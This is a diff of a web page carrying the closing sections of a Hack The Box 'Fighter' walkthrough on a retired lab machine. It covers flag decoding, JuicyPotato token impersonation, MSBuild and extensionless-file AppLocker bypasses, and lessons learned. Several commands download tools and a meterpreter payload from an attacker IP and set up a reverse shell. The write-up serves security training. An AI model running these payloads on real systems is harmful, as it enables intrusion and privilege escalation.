 password = ''.join([chr(x ^ 9) for x in obpass])
 print(password)  # OdioLaFeta
 </code></pre>
-<p>The <code>print_flag</code> function in <code>root.exe</code>:</p>
+<p>The <code>print_flag</code> function in <code class="article-code-short">root.exe</code>:</p>
 <ol>
 <li>Loops over a 32-byte buffer</li>
-<li>Subtracts <code>7</code> from each byte</li>
+<li>Subtracts <code class="article-code-short">7</code> from each byte</li>
 <li>Prints the result</li>
 </ol>
-<pre tabindex="0" aria-label="python code or terminal block 45"><code class="language-python" data-language="python">obflag = b'\x4b\x3f\x37\x38\x4a\x38\x4c\x40\x49\x4b\x40\x48\x37\x39\x4d\x3f\x4d\x49\x3a\x37\x4b\x3f\x49\x4b\x3a\x49\x4c\x3a\x38\x3b\x4a\x38'
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 45"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">obflag = b'\x4b\x3f\x37\x38\x4a\x38\x4c\x40\x49\x4b\x40\x48\x37\x39\x4d\x3f\x4d\x49\x3a\x37\x4b\x3f\x49\x4b\x3a\x49\x4c\x3a\x38\x3b\x4a\x38'
 flag = ''.join([chr(x - 7) for x in obflag]).lower()
 print(flag)  # d801c1[redacted]3be314c1
 </code></pre>
 <h3 id="getting-the-flag">Getting the Flag</h3>
-<pre tabindex="0" aria-label="powershell code or terminal block 46"><code class="language-powershell" data-language="powershell">.\root.exe OdioLaFeta
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 46"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">.\root.exe OdioLaFeta
 </code></pre>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 47"><code>d801c[redacted]d3be314c1
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 47"><span class="article-code-toolbar" data-language="text"></span><code>d801c[redacted]d3be314c1
 </code></pre>
 
 <p><strong>Reverse engineering is just following the data.</strong> You don't need to be a binary ninja to solve simple RE challenges:</p>
@@ -527,12 +527,12 @@ print(flag)  # d801c1[redacted]3be314c1
 <hr>
 <h2 id="alternative-paths">Alternative Paths</h2>
 <h3 id="juicypotato-token-impersonation">JuicyPotato (Token Impersonation)</h3>
-<p>From <code>sqlserv</code> (or <code>decoder</code>), we have <code>SeImpersonatePrivilege</code>:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 48"><code class="language-powershell" data-language="powershell">whoami /priv
+<p>From <code class="article-code-short">sqlserv</code> (or <code class="article-code-short">decoder</code>), we have <code>SeImpersonatePrivilege</code>:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 48"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">whoami /priv
 # SeImpersonatePrivilege ... Enabled
 </code></pre>
 <p>JuicyPotato exploits DCOM/RPC to impersonate <code>NT AUTHORITY\SYSTEM</code>. Since BITS is disabled on this box, we use a different CLSID:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 49"><code class="language-powershell" data-language="powershell"># Upload JuicyPotato.exe and nc64.exe to the whitelisted color directory
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 49"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell"># Upload JuicyPotato.exe and nc64.exe to the whitelisted color directory
 wget http://10.10.16.84/JuicyPotato.exe -outfile C:\windows\system32\spool\drivers\color\jp.exe
 wget http://10.10.16.84/nc64.exe -outfile C:\windows\system32\spool\drivers\color\nc64.exe
 
@@ -544,15 +544,15 @@ C:\windows\system32\spool\drivers\color\jp.exe -t * -p "C:\windows\system32\spoo
 </code></pre>
 <h3 id="msbuild-applocker-bypass">MSBuild AppLocker Bypass</h3>
 <p><code>msbuild.exe</code> is a trusted Windows binary that executes C# code from XML files. We can embed shellcode in an XML project file:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 50"><code class="language-powershell" data-language="powershell"># Generate C# shellcode with msfvenom
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 50"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell"># Generate C# shellcode with msfvenom
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.16.84 LPORT=443 -f csharp -v shellcode
 
 # Embed in MSBuild XML template, upload as sc.xml
 C:\Windows\microsoft.net\framework\v4.0.30319\msbuild.exe sc.xml
 </code></pre>
 <h3 id="extensionless-executables">Extensionless Executables</h3>
-<p>AppLocker blocks <code>.exe</code> but not extensionless files:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 51"><code class="language-powershell" data-language="powershell"># Upload as "met" (no extension)
+<p>AppLocker blocks <code class="article-code-short">.exe</code> but not extensionless files:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 51"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell"># Upload as "met" (no extension)
 wget 10.10.16.84/met.exe -outfile met
 
 # Execute directly
@@ -560,7 +560,7 @@ Start-Process -Filepath C:\programdata\met -Wait -NoNewWindow
 </code></pre>
 <h3 id="whitelisted-directory">Whitelisted Directory</h3>
 <p><code>C:\Windows\System32\spool\drivers\color</code> is world-writable and AppLocker-whitelisted:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 52"><code class="language-powershell" data-language="powershell">copy met C:\windows\system32\spool\drivers\color\met.exe
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 52"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">copy met C:\windows\system32\spool\drivers\color\met.exe
 # Works! Execute from there.
 </code></pre>
 <hr>
@@ -571,8 +571,8 @@ Start-Process -Filepath C:\programdata\met -Wait -NoNewWindow
 <p><code>xp_cmdshell</code> was "blocked" by a WAF, not disabled. PowerShell was "blocked" for 64-bit, but 32-bit worked. What seems impossible often just needs a different angle.</p>
 <h3 id="3-understand-windows-defenses">3. Understand Windows Defenses</h3>
 <ul>
-<li><strong>AppLocker:</strong> Blocks by path, publisher, or hash. Often has gaps (32-bit apps, whitelisted directories, built-in binaries like <code>msbuild</code>).</li>
-<li><strong>Windows Firewall:</strong> Can block outbound traffic. verify allowed ports before launching reverse shells.</li>
+<li><strong>AppLocker:</strong> Blocks by path, publisher, or hash. Often has gaps (32-bit apps, whitelisted directories, built-in binaries like <code class="article-code-short">msbuild</code>).</li>
+<li><strong>Windows Firewall:</strong> Can block outbound traffic. Verify allowed ports before launching reverse shells.</li>
 <li><strong>UAC/Token Privileges:</strong> <code>SeImpersonatePrivilege</code> opens doors to JuicyPotato and similar exploits.</li>
 </ul>
 <h3 id="4-kernel-drivers-system">4. Kernel Drivers = SYSTEM</h3>
@@ -580,14 +580,14 @@ Start-Process -Filepath C:\programdata\met -Wait -NoNewWindow
 <h3 id="5-blind-injection-techniques">5. Blind Injection Techniques</h3>
 <p>When you can't see output:</p>
 <ul>
-<li>Use <code>ping</code> + <code>tcpdump</code> for network confirmation</li>
-<li>Use <code>nslookup</code> + <code>tcpdump</code> for DNS exfiltration</li>
+<li>Use <code class="article-code-short">ping</code> + <code class="article-code-short">tcpdump</code> for network confirmation</li>
+<li>Use <code class="article-code-short">nslookup</code> + <code class="article-code-short">tcpdump</code> for DNS exfiltration</li>
 <li>Use <code>WAITFOR DELAY</code> for time-based confirmation</li>
 <li>Write output to files you can read via other means</li>
 </ul>
 <h3 id="6-scheduled-tasks-are-gold">6. Scheduled Tasks Are Gold</h3>
 <p>Any script that runs automatically and is writable by low-privilege users is a privilege escalation vector. Check:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 53"><code class="language-powershell" data-language="powershell">Get-ScheduledTask | Get-ScheduledTaskInfo
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 53"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">Get-ScheduledTask | Get-ScheduledTaskInfo
 schtasks /query /fo LIST /v
 </code></pre>
 <h3 id="7-reverse-engineering-basics">7. Reverse Engineering Basics</h3>
@@ -600,27 +600,24 @@ schtasks /query /fo LIST /v
 </ul>
 <hr>
 <h2 id="final-flags">Final Flags</h2>
-<pre tabindex="0" aria-label="Code or terminal block 54"><code>User: bb6163[redacted]35934297
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 54"><span class="article-code-toolbar" data-language="text"></span><code>User: bb6163[redacted]35934297
 Root: d801c1[redacted]bd3be314c1
 </code></pre>
-<p><strong>Fighter: Complete.</strong> </p>14:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L2a",null,{"headings":[{"id":"attack-chain","label":"Attack chain"},{"id":"step-1-network-reconnaissance","label":"Step 1: Network Reconnaissance"},{"id":"step-2-web-enumeration-and-subdomain-discovery","label":"Step 2: Web Enumeration & Subdomain Discovery"},{"id":"step-3-finding-the-login-page","label":"Step 3: Finding the Login Page"},{"id":"step-4-discovering-sql-injection","label":"Step 4: Discovering SQL Injection"},{"id":"step-5-exploiting-sql-injection-with-stacked-queries","label":"Step 5: Exploiting SQL Injection with Stacked Queries"},{"id":"step-6-waf-bypass-and-xp-cmdshell","label":"Step 6: WAF Bypass & xp_cmdshell"},{"id":"step-7-getting-a-shell-as-sqlserv","label":"Step 7: Getting a Shell as sqlserv"},{"id":"step-8-privilege-escalation-to-decoder","label":"Step 8: Privilege Escalation to decoder"},{"id":"step-9-getting-the-user-flag","label":"Step 9: Getting the User Flag"},{"id":"step-10-privilege-escalation-to-system","label":"Step 10: Privilege Escalation to SYSTEM"},{"id":"step-11-getting-the-root-flag","label":"Step 11: Getting the Root Flag"},{"id":"alternative-paths","label":"Alternative Paths"},{"id":"key-lessons-and-takeaways","label":"Key Lessons & Takeaways"},{"id":"final-flags","label":"Final Flags"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/106f8c978eea4b5833db7c4587ca2e1678f3f5a1/HTB-Fighter.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit 106f8c978eea",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"8 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2b"}}]]}]
-15:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-16:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-2c:T56d,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/#article","headline":"Hack The Box: Fighter Walkthrough","description":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user, and a vulnerable Capcom driver grants SYSTEM access.","url":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/","datePublished":"2026-06-11T15:14:00.000Z","dateModified":"2026-06-11T15:14:00.000Z","wordCount":3320,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/106f8c978eea4b5833db7c4587ca2e1678f3f5a1/HTB-Fighter.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Fighter Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"}]}]}17:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2c"}}]
-18:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next"}]
-19:["$","$L2d",null,{"children":["$","$1f",null,{"name":"Next.MetadataOutlet","children":"$@2e"}]}]
-20:["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}]
-21:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
-22:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
-23:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
-24:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
-25:["$","$L2f","40",{}]
-28:true
+<p><strong>Fighter: Complete.</strong> </p>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L25",null,{"children":["$","$L27",null,{"headings":[{"id":"attack-chain","label":"Attack chain"},{"id":"step-1-network-reconnaissance","label":"Step 1: Network Reconnaissance"},{"id":"step-2-web-enumeration-and-subdomain-discovery","label":"Step 2: Web Enumeration & Subdomain Discovery"},{"id":"step-3-finding-the-login-page","label":"Step 3: Finding the Login Page"},{"id":"step-4-discovering-sql-injection","label":"Step 4: Discovering SQL Injection"},{"id":"step-5-exploiting-sql-injection-with-stacked-queries","label":"Step 5: Exploiting SQL Injection with Stacked Queries"},{"id":"step-6-waf-bypass-and-xp-cmdshell","label":"Step 6: WAF Bypass & xp_cmdshell"},{"id":"step-7-getting-a-shell-as-sqlserv","label":"Step 7: Getting a Shell as sqlserv"},{"id":"step-8-privilege-escalation-to-decoder","label":"Step 8: Privilege Escalation to decoder"},{"id":"step-9-getting-the-user-flag","label":"Step 9: Getting the User Flag"},{"id":"step-10-privilege-escalation-to-system","label":"Step 10: Privilege Escalation to SYSTEM"},{"id":"step-11-getting-the-root-flag","label":"Step 11: Getting the Root Flag"},{"id":"alternative-paths","label":"Alternative Paths"},{"id":"key-lessons-and-takeaways","label":"Key Lessons & Takeaways"},{"id":"final-flags","label":"Final Flags"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/106f8c978eea4b5833db7c4587ca2e1678f3f5a1/HTB-Fighter.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$2","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit 106f8c978eea",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"8 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$28"}}]]}]
+14:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-finder",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":["Retired Hack The Box walkthroughs",[]]}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-hackback-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-hackback-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Hackback Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-eighteen-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-eighteen-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Eighteen Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
+15:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","children":"Projects"}],["$","$Ld","Research",{"href":"/research","children":"Research"}],["$","$Ld","Writing",{"href":"/writing","children":"Writing"}],["$","$Ld","Services",{"href":"/services","children":"Services"}],["$","$Ld","Contact",{"href":"/contact","children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":["© ",2026," Abdullah Kareem"]}]}]]}]
+29:T56d,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/#article","headline":"Hack The Box: Fighter Walkthrough","description":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user, and a vulnerable Capcom driver grants SYSTEM access.","url":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/","datePublished":"2026-06-11T15:14:00.000Z","dateModified":"2026-06-11T15:14:00.000Z","wordCount":3316,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/106f8c978eea4b5833db7c4587ca2e1678f3f5a1/HTB-Fighter.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Fighter Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"}]}]}16:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$29"}}]
+17:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/096f4e30bf4f349c.css","precedence":"next"}]
+18:["$","$L2a",null,{"children":["$","$1e",null,{"name":"Next.MetadataOutlet","children":"$@2b"}]}]
+1f:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
+20:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
+21:["$","$L2c","40",{}]
+24:true
 7:300
-2e:null
+2b:null
 7:C
-27:0
+23:0
 9:"$undefined"
 5:"$undefined"
-26:"$undefined"
-1a:"$undefined"
+22:"$undefined"
+19:"$undefined"
